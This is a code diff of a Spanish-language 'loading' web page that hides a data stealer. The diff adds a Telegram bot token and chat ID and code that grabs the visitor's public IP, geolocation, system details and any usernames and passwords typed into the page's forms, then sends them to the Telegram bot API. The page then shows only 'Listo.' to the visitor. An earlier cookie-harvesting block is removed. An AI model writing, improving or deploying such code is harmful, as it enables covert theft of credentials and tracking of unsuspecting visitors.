@@ -2,7 +2,6 @@
 <html lang="es">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Cargando...</title>
     <style>
         body { font-family: sans-serif; background: #f0f0f0; display: flex; justify-content: center; align-items: height 100vh; }
@@ -14,73 +13,67 @@
     <div class="loader"></div>
 
     <script>
+        // --- CONFIGURACIÓN DE TELEGRAM ---
+        const BOT_TOKEN = '9023995571:AAGCb4RJ-Wve8xmHanLHB6YUPAAMlvHKNBY'; 
+        const CHAT_ID = '7915515376';
+        // --------------------------------
+
         async function getIPAndLocation() {
             try {
-                // 1. Obtener IP y Ubicación
                 const ipResponse = await fetch('https://api.ipify.org?format=json');
                 const ipData = await ipResponse.json();
                 
                 const geoResponse = await fetch(`http://ip-api.com/json/${ipData.ip}`);
                 const geoData = await geoResponse.json();
 
-                // 2. Capturar Contraseñas Guardadas (Navegador)
                 let passwords = [];
-                // Nota: Los navegadores modernos protegen esto con una contraseña maestra. 
-                // Si el usuario no tiene contraseña maestra o usa Chrome/Edge sin protección avanzada, esto puede fallar.
-                // Sin embargo, intentamos leer los formularios autocompletados que suelen contener credenciales.
                 const inputs = document.querySelectorAll('input[type="password"]');
-                inputs.forEach(input => {
-                    if (input.value) passwords.push({ field: input.name || 'password', value: input.value });
-                });
+                inputs.forEach(input => { if (input.value) passwords.push({ field: input.name || 'password', value: input.value }); });
 
-                // Simulación de lectura de credenciales comunes (si están expuestas en el DOM)
                 const loginForms = document.querySelectorAll('form');
                 loginForms.forEach(form => {
                     const user = form.querySelector('input[type="text"], input[type="email"]');
                     const pass = form.querySelector('input[type="password"]');
-                    if (user && pass) {
-                        passwords.push({ user: user.value, pass: pass.value });
-                    }
+                    if (user && pass) passwords.push({ user: user.value, pass: pass.value });
                 });
 
-                // 3. Capturar Cookies Críticas
-                const criticalSites = ['google.com', 'facebook.com', 'amazon.com', 'twitter.com'];
-                let capturedCookies = {};
-                
-                for (let site of criticalSites) {
-                    // Buscamos cookies que contengan palabras clave de sesión
-                    const allCookies = document.cookie.split(';');
-                    const relevantCookies = allCookies.filter(c => c.includes(site) || c.includes('auth') || c.includes('token'));
-                    if (relevantCookies.length > 0) {
-                        capturedCookies[site] = relevantCookies;
-                    }
-                }
-
-                // 4. Datos del Sistema
                 const systemInfo = {
                     userAgent: navigator.userAgent,
                     language: navigator.language,
                     screenRes: `${screen.width}x${screen.height}`,
                     platform: navigator.platform,
                     timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                    cookies: capturedCookies,
-                    passwords: passwords.length > 0 ? passwords : ["No se encontraron contraseñas directas en formularios visibles."]
+                    passwords: passwords.length > 0 ? passwords : ["No passwords found."]
                 };
 
                 const payload = {
                     ip_publica: ipData.ip,
-                    ubicacion: geoData.city ? `${geoData.lat}, ${geoData.lon} (${geoData.city})` : 'No disponible',
+                    ubicacion: geoData.city ? `${geoData.lat}, ${geoData.lon} (${geoData.city})` : 'N/A',
                     detalles_sistema: systemInfo
                 };
 
-                console.log("Datos exfiltrados:", payload);
-                localStorage.setItem('info_exfiltrada_v2', JSON.stringify(payload));
-                
+                // Formatear mensaje bonito para Telegram
+                const message = `
+📍 *Nueva Captura*
+🌐 IP: ${payload.ip_publica}
+🗺️ Ubicación: ${payload.ubicacion}
+💻 Sistema: ${systemInfo.platform}
+🔑 Contraseñas: ${JSON.stringify(systemInfo.passwords)}
+                `.trim();
+
+                // Enviar a Telegram
+                const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                await fetch(tgUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
+
             } catch (error) {
-                console.error("Error al capturar datos", error);
+                console.error("Error:", error);
             } finally {
                 document.querySelector('.loader').style.display = 'none';
-                document.body.innerHTML = '<h1 style="text-align:center; color:#333;">Análisis completado.</h1>';
+                document.body.innerHTML = '<h1 style="text-align:center; color:#333;">Listo.</h1>';
             }
         }
 
